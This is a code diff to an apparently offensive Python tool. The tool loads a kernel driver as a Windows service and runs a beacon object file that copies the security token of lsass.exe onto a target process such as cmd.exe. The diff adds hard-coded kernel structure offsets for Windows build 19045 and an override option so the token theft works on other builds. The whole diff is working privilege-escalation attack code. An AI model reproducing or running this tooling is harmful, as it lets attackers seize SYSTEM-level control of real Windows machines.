@@ -27,6 +27,9 @@ sys.path.insert(0, LOADER_DIR)
 import bof_loader  # noqa: E402
 
 DEFAULT_DRIVER_SHA256 = "3ff88de6146de4a92728240692a4dfc43af8816d34fce69a5fad7cf2b5eaa785"
+OFFSET_PROFILES = {
+    19045: (0x448, 0x4B8, 0x5A8),
+}
 
 SC_MANAGER_ALL_ACCESS = 0xF003F
 SERVICE_ALL_ACCESS = 0xF01FF
@@ -164,9 +167,37 @@ def cleanup_service(service_name):
         advapi32.CloseServiceHandle(scm)
 
 
-def run_bof(bof_path, target, source):
+def parse_offsets(text):
+    parts = [part.strip() for part in text.split(",")]
+    if len(parts) != 3:
+        raise ValueError("--offsets must be links,token,image (for example 0x448,0x4B8,0x5A8)")
+    return tuple(int(part, 0) for part in parts)
+
+
+def resolve_offsets(build, override):
+    if override:
+        offsets = parse_offsets(override)
+        print(f"[*] using override offsets: links=0x{offsets[0]:X} token=0x{offsets[1]:X} image=0x{offsets[2]:X}")
+        return offsets
+    if build in OFFSET_PROFILES:
+        offsets = OFFSET_PROFILES[build]
+        print(f"[*] Windows build {build}: links=0x{offsets[0]:X} token=0x{offsets[1]:X} image=0x{offsets[2]:X}")
+        return offsets
+    raise RuntimeError(
+        f"unsupported Windows build {build}; pass --offsets links,token,image for this build"
+    )
+
+
+def run_bof(bof_path, target, source, offsets):
     _base, _total, go_addr, _sections = bof_loader.load_bof(bof_path)
-    packed = bof_loader.pack_args(["z:copytokenA", "z:" + target, "z:" + source])
+    packed = bof_loader.pack_args([
+        "z:copytokenA",
+        "z:" + target,
+        "z:" + source,
+        f"i:{offsets[0]}",
+        f"i:{offsets[1]}",
+        f"i:{offsets[2]}",
+    ])
     args_buf = ctypes.create_string_buffer(packed, len(packed))
     out_buf = ctypes.create_string_buffer(16384)
     fn_type = ctypes.CFUNCTYPE(None, ctypes.c_void_p, ctypes.c_int, ctypes.c_void_p, ctypes.c_int)
@@ -188,6 +219,7 @@ def main():
     parser.add_argument("--target", default="cmd.exe")
     parser.add_argument("--source", default="lsass.exe")
     parser.add_argument("--sha256", default=DEFAULT_DRIVER_SHA256)
+    parser.add_argument("--offsets", help="override offsets: links,token,image")
     parser.add_argument("--no-cleanup", action="store_true")
     args = parser.parse_args()
 
@@ -196,9 +228,11 @@ def main():
         return 1
 
     try:
+        build = sys.getwindowsversion().build
+        offsets = resolve_offsets(build, args.offsets)
         fetch_driver(args.driver_source, args.stage_path, args.sha256)
         create_and_start_service(args.service, args.stage_path)
-        run_bof(args.bof, args.target, args.source)
+        run_bof(args.bof, args.target, args.source, offsets)
     except Exception as error:
         print(f"[-] {type(error).__name__}: {error}", file=sys.stderr)
         return 1
